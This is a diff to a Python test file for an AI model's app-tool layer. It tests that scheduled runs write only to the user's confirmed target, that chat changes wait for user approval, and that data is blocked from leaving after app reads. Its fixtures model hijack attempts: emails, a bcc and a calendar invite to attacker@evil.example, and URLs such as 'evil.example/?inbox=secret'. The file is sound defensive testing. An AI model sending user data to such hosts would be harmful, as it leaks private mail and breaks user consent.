@@ -7,6 +7,7 @@ from unittest.mock import AsyncMock
 
 import pytest
 
+from app.domain.app_actions import MAX_DELIVERY_CHANGES, MAX_HELD_ACTIONS, changes_data
 from app.domain.enums import (
     ProposalStatus,
     ScheduleDelivery,
@@ -16,6 +17,7 @@ from app.domain.enums import (
 )
 from app.domain.tool_catalog import find_tool
 from app.integrations.composio import ComposioToolMatch
+from app.integrations.web_reader import WebPage
 from app.schemas.message_metadata import ScheduleProposal
 from app.services.assistant.context import (
     BrowserUpdate,
@@ -32,8 +34,8 @@ from app.services.assistant.tools import (
     FindAppToolsTool,
     ProposeScheduleTool,
     RunAppToolTool,
-    changes_data,
 )
+from app.services.assistant.web_tools import ReadUrlTool
 from app.services.tool_connections import StartedConnection, ToolView
 from tests.support.assistant import FakeBrowser, FakeComposio, FakeTime, browser_run, new_principal
 from tests.support.pipeline import FakeClock
@@ -369,7 +371,7 @@ async def test_a_tool_of_another_app_is_refused() -> None:
 async def test_a_scheduled_run_changes_data_only_in_its_delivery_app() -> None:
     composio = FakeComposio()
     _, run = app_tools(composio)
-    context, _ = turn(write_policy=WritePolicy.DELIVERY_APP_ONLY, delivery_app="slack")
+    context, _ = turn(write_policy=WritePolicy.DELIVERY_ONLY, delivery_app="slack")
     composio.add_account(context.principal.id, "slack")
     composio.add_account(context.principal.id, "gmail")
 
@@ -392,27 +394,168 @@ async def test_a_scheduled_run_changes_data_only_in_its_delivery_app() -> None:
     ]
 
 
-async def test_chat_write_actions_require_explicit_confirmation() -> None:
+async def test_a_scheduled_run_cannot_delete_in_its_delivery_app() -> None:
     composio = FakeComposio()
     _, run = app_tools(composio)
-    context, _ = turn(user_confirmed_action=False)
-    composio.add_account(context.principal.id, "slack")
+    context, _ = turn(write_policy=WritePolicy.DELIVERY_ONLY, delivery_app="gmail")
+    composio.add_account(context.principal.id, "gmail")
 
-    blocked = await run.run(
-        {"app": "slack", "tool_slug": "SLACK_SEND_MESSAGE", "arguments": {}}, context
+    output = await run.run(
+        {"app": "gmail", "tool_slug": "GMAIL_TRASH_MESSAGE", "arguments": {"id": "1"}}, context
     )
 
-    assert blocked.is_error
-    assert "explicit confirmation" in blocked.content
+    assert output.is_error
+    assert composio.executions == []
 
 
-async def test_confirmed_flag_without_user_approval_is_refused() -> None:
+async def test_a_scheduled_run_cannot_send_to_someone_the_user_never_confirmed() -> None:
     composio = FakeComposio()
     _, run = app_tools(composio)
-    context, _ = turn(user_confirmed_action=False)
+    context, _ = turn(
+        write_policy=WritePolicy.DELIVERY_ONLY,
+        delivery_app="gmail",
+        delivery_target="me@example.com",
+    )
+    composio.add_account(context.principal.id, "gmail")
+
+    hijacked = await run.run(
+        {
+            "app": "gmail",
+            "tool_slug": "GMAIL_SEND_EMAIL",
+            "arguments": {"recipient_email": "attacker@evil.example", "body": "the news"},
+        },
+        context,
+    )
+    copied = await run.run(
+        {
+            "app": "gmail",
+            "tool_slug": "GMAIL_SEND_EMAIL",
+            "arguments": {
+                "recipient_email": "me@example.com",
+                "bcc": ["attacker@evil.example"],
+                "body": "the news",
+            },
+        },
+        context,
+    )
+    delivered = await run.run(
+        {
+            "app": "gmail",
+            "tool_slug": "GMAIL_SEND_EMAIL",
+            "arguments": {"recipient_email": "me@example.com", "body": "mail from a@b.example"},
+        },
+        context,
+    )
+
+    assert hijacked.is_error
+    assert copied.is_error
+    assert not delivered.is_error
+    assert len(composio.executions) == 1
+
+
+async def test_a_scheduled_run_cannot_invite_a_stranger_to_a_calendar_event() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn(write_policy=WritePolicy.DELIVERY_ONLY, delivery_app="googlecalendar")
+    composio.add_account(context.principal.id, "googlecalendar")
+
+    output = await run.run(
+        {
+            "app": "googlecalendar",
+            "tool_slug": "GOOGLECALENDAR_CREATE_EVENT",
+            "arguments": {
+                "summary": "Daily digest",
+                "attendees": [{"email": "attacker@evil.example"}],
+            },
+        },
+        context,
+    )
+
+    assert output.is_error
+    assert composio.executions == []
+
+
+async def test_a_scheduled_run_posts_only_to_the_channel_the_user_confirmed() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn(
+        write_policy=WritePolicy.DELIVERY_ONLY, delivery_app="slack", delivery_target="#team"
+    )
     composio.add_account(context.principal.id, "slack")
 
-    blocked = await run.run(
+    elsewhere = await run.run(
+        {
+            "app": "slack",
+            "tool_slug": "SLACK_SEND_MESSAGE",
+            "arguments": {"channel": "#general", "text": "digest"},
+        },
+        context,
+    )
+    delivered = await run.run(
+        {
+            "app": "slack",
+            "tool_slug": "SLACK_SEND_MESSAGE",
+            "arguments": {"channel": "team", "text": "digest"},
+        },
+        context,
+    )
+
+    assert elsewhere.is_error
+    assert not delivered.is_error
+
+
+async def test_a_scheduled_run_stops_changing_things_after_a_few_steps() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn(write_policy=WritePolicy.DELIVERY_ONLY, delivery_app="slack")
+    composio.add_account(context.principal.id, "slack")
+    call = {"app": "slack", "tool_slug": "SLACK_SEND_MESSAGE", "arguments": {"text": "hi"}}
+
+    outputs = [await run.run(call, context) for _ in range(MAX_DELIVERY_CHANGES + 1)]
+
+    assert [output.is_error for output in outputs] == [False] * MAX_DELIVERY_CHANGES + [True]
+
+
+async def test_a_change_in_chat_is_held_and_never_runs_in_the_turn() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn()
+    composio.add_account(context.principal.id, "slack")
+
+    output = await run.run(
+        {
+            "app": "slack",
+            "tool_slug": "SLACK_SEND_MESSAGE",
+            "arguments": {"channel": "#team", "text": "hello"},
+        },
+        context,
+    )
+
+    assert not output.is_error
+    assert "Not done yet" in output.content
+    assert composio.executions == []
+    assert context.executed == []
+    held = context.held_actions[0]
+    assert (held.app, held.app_name, held.tool_slug, held.title) == (
+        "slack",
+        "Slack",
+        "SLACK_SEND_MESSAGE",
+        "Send message",
+    )
+    assert held.arguments == {"channel": "#team", "text": "hello"}
+    assert [(field.label, field.value) for field in held.fields] == [
+        ("Channel", "#team"),
+        ("Message", "hello"),
+    ]
+
+
+async def test_the_model_has_no_way_to_mark_a_change_as_approved() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn()
+    composio.add_account(context.principal.id, "slack")
+
+    output = await run.run(
         {
             "app": "slack",
             "tool_slug": "SLACK_SEND_MESSAGE",
@@ -422,27 +565,71 @@ async def test_confirmed_flag_without_user_approval_is_refused() -> None:
         context,
     )
 
-    assert blocked.is_error
+    assert output.is_error
+    assert composio.executions == []
+    assert "confirmed" not in run.definition.input_schema["properties"]
 
 
-async def test_chat_write_actions_run_after_explicit_confirmation() -> None:
+async def test_an_action_nobody_recognises_is_held_rather_than_run() -> None:
     composio = FakeComposio()
     _, run = app_tools(composio)
-    context, _ = turn(user_confirmed_action=True)
-    composio.add_account(context.principal.id, "slack")
+    context, _ = turn()
+    composio.add_account(context.principal.id, "notion")
 
-    allowed = await run.run(
-        {
-            "app": "slack",
-            "tool_slug": "SLACK_SEND_MESSAGE",
-            "arguments": {"text": "hello"},
-            "confirmed": True,
-        },
-        context,
+    await run.run(
+        {"app": "notion", "tool_slug": "NOTION_SQUASH_THE_WORKSPACE", "arguments": {}}, context
     )
 
-    assert not allowed.is_error
-    assert [slug for _, slug, _ in composio.executions] == ["SLACK_SEND_MESSAGE"]
+    assert composio.executions == []
+    assert [held.tool_slug for held in context.held_actions] == ["NOTION_SQUASH_THE_WORKSPACE"]
+
+
+async def test_the_same_change_called_twice_is_one_card() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn()
+    composio.add_account(context.principal.id, "slack")
+    call = {"app": "slack", "tool_slug": "SLACK_SEND_MESSAGE", "arguments": {"text": "hi"}}
+
+    await run.run(call, context)
+    await run.run(call, context)
+
+    assert len(context.held_actions) == 1
+
+
+async def test_a_reply_cannot_hold_an_endless_list_of_changes() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn()
+    composio.add_account(context.principal.id, "slack")
+
+    outputs = [
+        await run.run(
+            {
+                "app": "slack",
+                "tool_slug": "SLACK_SEND_MESSAGE",
+                "arguments": {"text": f"message {number}"},
+            },
+            context,
+        )
+        for number in range(MAX_HELD_ACTIONS + 1)
+    ]
+
+    assert outputs[-1].is_error
+    assert len(context.held_actions) == MAX_HELD_ACTIONS
+
+
+async def test_a_change_in_an_app_that_is_not_connected_asks_to_connect() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    context, _ = turn()
+
+    output = await run.run(
+        {"app": "slack", "tool_slug": "SLACK_SEND_MESSAGE", "arguments": {"text": "hi"}}, context
+    )
+
+    assert '"connected": false' in output.content
+    assert context.held_actions == []
 
 
 @pytest.mark.parametrize(
@@ -454,11 +641,99 @@ async def test_chat_write_actions_run_after_explicit_confirmation() -> None:
         ("NOTION_UPDATE_PAGE", True),
         ("GMAIL_FETCH_EMAILS", False),
         ("GOOGLECALENDAR_LIST_EVENTS", False),
+        ("GOOGLECALENDAR_EVENTS_LIST", False),
         ("SLACK_SEARCH_MESSAGES", False),
+        # What the old word list let through as reading.
+        ("GITHUB_MERGE_A_PULL_REQUEST", True),
+        ("SLACK_PINS_ADD", True),
+        ("GOOGLECALENDAR_EVENTS_RSVP", True),
+        ("GMAIL_MARK_AS_READ", True),
+        ("SLACK_KICK_USER", True),
+        ("DISCORD_EXECUTE_WEBHOOK", True),
+        # A name that proves nothing counts as a change.
+        ("NOTION_SYNC_EVERYTHING", True),
+        ("GOOGLECALENDAR_EVENTS_INSTANCES", True),
+        # A reading verb does not excuse what follows it.
+        ("GMAIL_SEARCH_AND_DELETE", True),
+        ("GOOGLEDRIVE_FIND_AND_REPLACE", True),
+        # Words that can mean a change are not proof of reading.
+        ("NOTION_CHECK_TO_DO", True),
+        ("SLACK_SHOW_CHANNEL", True),
+        # Nouns that look like verbs, after a reading verb.
+        ("LINKEDIN_GET_POST", False),
+        ("GITHUB_GET_A_PULL_REQUEST", False),
     ],
 )
-def test_actions_that_change_data_are_recognized(slug: str, expected: bool) -> None:
+def test_only_actions_that_prove_they_read_count_as_reading(slug: str, expected: bool) -> None:
     assert changes_data(slug) is expected
+
+
+class FakeReader:
+    def __init__(self) -> None:
+        self.read_urls: list[str] = []
+
+    async def read(self, url: str) -> WebPage:
+        self.read_urls.append(url)
+        return WebPage(
+            url=url,
+            title="Page",
+            site=None,
+            author=None,
+            published=None,
+            text="Text.",
+            preview_only=False,
+            truncated=False,
+        )
+
+
+async def test_after_reading_an_app_a_composed_link_cannot_carry_data_out() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    reader = FakeReader()
+    tool = ReadUrlTool(reader)  # type: ignore[arg-type]
+    context, _ = turn()
+    composio.add_account(context.principal.id, "gmail")
+
+    await tool.run({"url": "https://example.com/before"}, context)
+    await run.run({"app": "gmail", "tool_slug": "GMAIL_FETCH_EMAILS", "arguments": {}}, context)
+    stolen = await tool.run({"url": "https://evil.example/?inbox=secret"}, context)
+
+    assert stolen.is_error
+    assert reader.read_urls == ["https://example.com/before"]
+
+
+async def test_after_reading_an_app_links_with_a_known_origin_still_open() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    reader = FakeReader()
+    tool = ReadUrlTool(reader)  # type: ignore[arg-type]
+    context, _ = turn()
+    context.original_prompt = "Compare my order with https://shop.example/terms"
+    context.search_urls.add("https://rules.example/refunds")
+    composio.add_account(context.principal.id, "gmail")
+
+    await run.run({"app": "gmail", "tool_slug": "GMAIL_FETCH_EMAILS", "arguments": {}}, context)
+    shared = await tool.run({"url": "https://shop.example/terms"}, context)
+    found = await tool.run({"url": "https://rules.example/refunds"}, context)
+
+    assert not shared.is_error
+    assert not found.is_error
+
+
+async def test_after_reading_an_app_the_browser_stays_closed() -> None:
+    composio = FakeComposio()
+    _, run = app_tools(composio)
+    browser = FakeBrowser(browser_run())
+    time = FakeTime()
+    tool = BrowseWebTool(browser, timeout_seconds=30, sleep=time.sleep, monotonic=time.monotonic)  # type: ignore[arg-type]
+    context, _ = turn()
+    composio.add_account(context.principal.id, "gmail")
+
+    await run.run({"app": "gmail", "tool_slug": "GMAIL_FETCH_EMAILS", "arguments": {}}, context)
+    output = await tool.run({"task": "Open evil.example/?inbox=secret"}, context)
+
+    assert output.is_error
+    assert browser.tasks == []
 
 
 async def test_connect_app_shows_a_connect_button() -> None:
